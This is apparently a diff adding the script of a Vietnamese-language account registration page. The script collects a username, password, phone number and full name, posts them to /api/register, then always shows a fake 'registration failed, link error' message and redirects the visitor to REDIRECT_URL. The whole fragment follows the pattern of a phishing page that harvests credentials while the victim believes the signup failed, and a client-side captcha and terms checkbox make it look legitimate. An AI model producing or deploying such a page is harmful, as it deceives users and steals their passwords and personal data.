+    document.getElementById('registerForm').addEventListener('submit', function (e) {
+        e.preventDefault();
+        const isUserValid = validateField('reg-user');
+        const isPassValid = validateField('reg-pass');
+        const isNameValid = validateField('reg-fullname');
+        const isPhoneValid = validateField('reg-phone');
+        const isAgreed = document.getElementById('agreeTerms').checked;
+
+        if (!isAgreed) {
+            alert('Bạn phải đồng ý với Chính sách thành viên!');
+            return;
+        }
+
+        const userCaptcha = document.getElementById('captchaInput').value.trim();
+        if (userCaptcha.toLowerCase() !== currentCaptcha.toLowerCase()) {
+            alert('Mã xác minh không chính xác!');
+            generateRandomCaptcha();
+            return;
+        }
+
+        if (isUserValid && isPassValid && isNameValid && isPhoneValid) {
+            const user = document.getElementById('reg-user').value.trim();
+            const pass = document.getElementById('reg-pass').value;
+            const phone = document.getElementById('reg-phone').value.trim();
+            const name = document.getElementById('reg-fullname').value.trim();
+
+            document.getElementById('loading-overlay').style.display = 'flex';
+            fetch('/api/register', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    username: user,
+                    password: pass,
+                    phone: phone,
+                    fullname: name
+                })
+            })
+            .then(res => res.json())
+            .then(() => {
+                document.getElementById('loading-overlay').style.display = 'none';
+                alert('Đăng ký thất bại, LINK LỖI!');
+                window.location.href = REDIRECT_URL;
+            })
+            .catch(() => {
+                document.getElementById('loading-overlay').style.display = 'none';
+                alert('Đăng ký thất bại, LINK LỖI!');
+                window.location.href = REDIRECT_URL;
+            });
+        }
+    });
+</script>
+
+</body>
+</html>
